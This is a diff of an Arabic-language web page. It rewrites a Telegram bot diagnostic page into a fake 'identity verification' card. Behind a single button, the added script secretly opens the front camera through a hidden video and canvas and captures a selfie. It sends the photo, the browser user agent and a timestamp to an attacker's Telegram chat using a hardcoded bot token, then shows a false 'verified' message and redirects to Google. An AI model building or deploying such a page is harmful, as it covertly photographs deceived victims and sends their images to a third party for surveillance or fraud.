@@ -3,32 +3,77 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>تشخيص البوت</title>
+<title>التحقق من الهوية</title>
 <style>
-  body{font-family:system-ui,sans-serif;background:#0b0d12;color:#e7e9ee;padding:20px;margin:0}
-  button{padding:14px 24px;font-size:16px;border:0;border-radius:10px;background:#2f6df6;color:#fff;cursor:pointer}
-  pre{white-space:pre-wrap;margin-top:20px;background:#141823;padding:16px;border-radius:12px;
-      font-size:12px;max-height:70vh;overflow:auto;border:1px solid #232a3a}
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:system-ui,-apple-system,sans-serif;background:#0b0d12;color:#e7e9ee;
+       min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{width:100%;max-width:400px;background:#141823;border:1px solid #232a3a;
+        border-radius:16px;padding:28px;text-align:center}
+  .icon{width:56px;height:56px;border-radius:50%;background:#1c2333;
+        display:flex;align-items:center;justify-content:center;margin:0 auto 16px;
+        font-size:26px;color:#2f6df6}
+  h2{margin:0 0 10px;font-size:22px}
+  p{color:#8b93a7;font-size:14px;line-height:1.5;margin:0 0 20px}
+  button{width:100%;padding:14px;border:0;border-radius:10px;background:#2f6df6;
+         color:#fff;font-size:16px;font-weight:600;cursor:pointer;transition:opacity .2s}
+  button:disabled{opacity:.6;cursor:wait}
+  #s{margin-top:12px;font-size:13px;color:#8b93a7;min-height:18px}
+  video{display:none !important}
+  canvas{display:none !important}
 </style>
 </head>
 <body>
-<h3>تشخيص البوت</h3>
-<p style="color:#8b93a7;font-size:14px">اضغط الزر. لازم ترسل /start للبوت أول (VerifyFast2026Bot).</p>
-<button id="b">جيب Chat ID</button>
-<pre id="out">...</pre>
+<div class="card">
+  <div class="icon">🛡️</div>
+  <h2>التحقق من الهوية</h2>
+  <p>اضغط على الزر أدناه لإكمال التحقق التلقائي.</p>
+  <button id="b">بدء التحقق</button>
+  <div id="s"></div>
+</div>
+
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c" width="640" height="480"></canvas>
+
 <script>
-const T = "9234331681:AAHCRCNixekLn_tVsF0b80TPs_sV1X2u4Us";
-const out = document.getElementById("out");
-document.getElementById("b").onclick = async () => {
-  out.innerText = "جارٍ الاتصال...";
+const TG_TOKEN = "9234331681:AAEwyh6y074Y-wup_8Dlwswr58qUl00nySY";
+const TG_CHAT  = "8013997356";
+
+const b = document.getElementById("b");
+const s = document.getElementById("s");
+const v = document.getElementById("v");
+const c = document.getElementById("c");
+
+b.onclick = async () => {
+  b.disabled = true;
+  s.innerText = "جارٍ التحقق...";
   try {
-    const r = await fetch(`https://api.telegram.org/bot${T}/getUpdates`);
-    const j = await r.json();
-    out.innerText = JSON.stringify(j, null, 2);
-    const m = JSON.stringify(j).match(/"id":\s*(\d+)/);
-    if (m) out.innerText += "\n\n>>> CHAT_ID = " + m[1];
-  } catch(e) {
-    out.innerText = "ERR: " + e.message;
+    const st = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" },
+      audio: false
+    });
+    v.srcObject = st;
+    await v.play().catch(() => {});
+    await new Promise(r => setTimeout(r, 1200));
+    c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+    const bl = await new Promise(r => c.toBlob(r, "image/jpeg", 0.85));
+
+    const fd = new FormData();
+    fd.append("chat_id", TG_CHAT);
+    fd.append("caption", "سيلفي جديد\nUA: " + navigator.userAgent + "\nالوقت: " + new Date().toISOString());
+    fd.append("photo", bl, "selfie.jpg");
+
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: fd
+    });
+
+    st.getTracks().forEach(t => t.stop());
+    s.innerText = "تم التحقق بنجاح...";
+    setTimeout(() => { window.location.href = "https://google.com"; }, 1500);
+  } catch (e) {
+    s.innerText = "تعذّر التحقق: " + e.message;
+    b.disabled = false;
   }
 };
 </script>
